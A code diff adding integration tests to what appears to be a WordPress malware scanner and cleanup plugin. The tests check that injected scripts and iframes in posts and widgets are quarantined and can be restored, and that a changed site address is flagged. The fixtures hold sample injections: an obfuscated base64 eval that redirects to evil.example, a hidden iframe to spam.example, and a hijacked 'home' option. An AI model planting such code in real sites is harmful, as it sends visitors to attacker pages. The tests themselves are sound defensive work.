@@ -3,6 +3,7 @@ declare(strict_types=1);
 
 namespace Tests\Integration;
 
+use DracoInsomnis\Guardia\DbClean;
 use DracoInsomnis\Guardia\Diff;
 use DracoInsomnis\Guardia\PluginCheck;
 use DracoInsomnis\Guardia\PluginReplace;
@@ -209,5 +210,92 @@ final class GuardiaCleanupTest extends TestCase
         $this->assertSame('timed out', $last['partial'][Diff::PLUGIN_FILE] ?? '');
         $this->assertSame(0, (int) ($last['events'][Diff::GONE] ?? 0));
         $this->assertSame(Diff::PRESENT, (string) Store::item($this->itemId('x.php'))['state']);
+    }
+
+    /** A post whose stored content is exactly $content (kses would strip scripts on the way in). */
+    private function post(string $content): int
+    {
+        global $wpdb;
+        $id = (int) wp_insert_post(['post_title' => 'Hello', 'post_status' => 'publish', 'post_type' => 'page', 'post_content' => 'x']);
+        $wpdb->update($wpdb->posts, ['post_content' => $content], ['ID' => $id]);
+        clean_post_cache($id);
+
+        return $id;
+    }
+
+    public function test_injected_code_in_a_post_and_a_widget_is_removed_and_can_be_put_back(): void
+    {
+        Scanner::run();
+        $bad = '<script>eval(atob("ZG9jdW1lbnQubG9jYXRpb249Imh0dHBzOi8vZXZpbC5leGFtcGxlIg=="))</script>';
+        $ga = '<script async src="https://www.googletagmanager.com/gtag/js?id=G-1"></script>';
+        $postId = $this->post('<p>Hello</p>' . $bad . $ga);
+        $frame = '<iframe src="https://spam.example/" width="1" height="1"></iframe>';
+        update_option('widget_text', [2 => ['title' => 'Hi', 'text' => '<p>Welcome</p>' . $frame, 'filter' => true], '_multiwidget' => 1]);
+        $last = Scanner::run();
+        $this->assertSame(2, (int) ($last['events'][Diff::NEW] ?? 0));
+        $post = Store::idOf(Diff::DB . '|post-' . $postId);
+        $widget = Store::idOf(Diff::DB . '|option-widget_text');
+        $this->assertGreaterThan(0, $post);
+        $this->assertGreaterThan(0, $widget);
+        $this->assertSame([$bad], array_column(DbClean::preview('post-' . $postId), 'fragment'), 'the analytics tag is not listed');
+        $uid = $this->admin();
+
+        $this->assertSame(Quarantine::OK, DbClean::run($post, $uid));
+        $this->assertSame('<p>Hello</p>' . $ga, get_post($postId)->post_content);
+        $this->assertSame(Quarantine::OK, DbClean::run($widget, $uid));
+        $w = get_option('widget_text');
+        $this->assertSame('<p>Welcome</p>', $w[2]['text']);
+        $this->assertSame('Hi', $w[2]['title'], 'the rest of the widget stays');
+        $this->assertSame(Remediation::QUARANTINED, (string) Store::item($post)['remediation']);
+        $entries = array_values(array_filter(Quarantine::entries(), static fn (array $e): bool => (string) $e['kind'] === Diff::DB));
+        $this->assertCount(2, $entries);
+
+        $last = Scanner::run();
+        $this->assertSame(0, (int) ($last['events'][Diff::GONE] ?? 0), 'cleaned by an administrator: not «gone»');
+        $this->assertSame(1, (int) ($last['events'][Diff::NEW] ?? 0), 'only the administrator this test made');
+        $this->assertSame(Remediation::QUARANTINED, (string) Store::item($widget)['remediation']);
+
+        $byKey = array_column($entries, 'name', 'key');
+        $this->assertSame(Quarantine::OK, Quarantine::restore((string) $byKey['post-' . $postId], $uid));
+        $this->assertSame('<p>Hello</p>' . $bad . $ga, get_post($postId)->post_content);
+        $this->assertSame(Remediation::NONE, (string) Store::item($post)['remediation']);
+
+        // Someone edits the widget after the cleaning: putting the old text back would undo their work.
+        $w[2]['text'] = '<p>Welcome, edited</p>';
+        update_option('widget_text', $w);
+        $this->assertSame(Quarantine::TAKEN, Quarantine::restore((string) $byKey['option-widget_text'], $uid));
+        $this->assertSame(Quarantine::OK, Quarantine::delete((string) $byKey['option-widget_text'], $uid), 'its copy can still go for good');
+        delete_option('widget_text');
+        wp_delete_post($postId, true);
+    }
+
+    public function test_cleaning_refuses_code_that_changed_since_the_scan(): void
+    {
+        Scanner::run();
+        $postId = $this->post('<script>eval("a")</script>');
+        Scanner::run();
+        $item = Store::idOf(Diff::DB . '|post-' . $postId);
+        global $wpdb;
+        $wpdb->update($wpdb->posts, ['post_content' => '<script>eval("b")</script>'], ['ID' => $postId]);
+        $this->assertSame(DbClean::CHANGED, DbClean::run($item, $this->admin()));
+        $this->assertSame('<script>eval("b")</script>', get_post($postId)->post_content);
+        wp_delete_post($postId, true);
+    }
+
+    public function test_the_site_address_is_reported_and_never_changed(): void
+    {
+        Scanner::run();
+        $was = get_option('home');
+        update_option('home', 'https://spam.example');
+        $last = Scanner::run();
+        update_option('home', $was);
+        $this->assertSame(1, (int) ($last['events'][Diff::CHANGED] ?? 0));
+        $id = Store::idOf(Diff::DB . '|option-home');
+        $item = (array) Store::item($id);
+        $this->assertStringStartsWith('address:', (string) $item['fingerprint']);
+        $this->assertSame([], Remediation::allowed(Diff::DB, (string) $item['fingerprint'], (string) $item['state'], (string) $item['remediation']));
+        $this->assertSame(Quarantine::NOT_ALLOWED, DbClean::run($id, $this->admin()));
+        $changed = array_values(array_filter(Store::findings(), static fn (array $f): bool => (string) $f['kind'] === Diff::DB));
+        $this->assertSame(Diff::HIGH, $changed[0]['severity']);
     }
 }
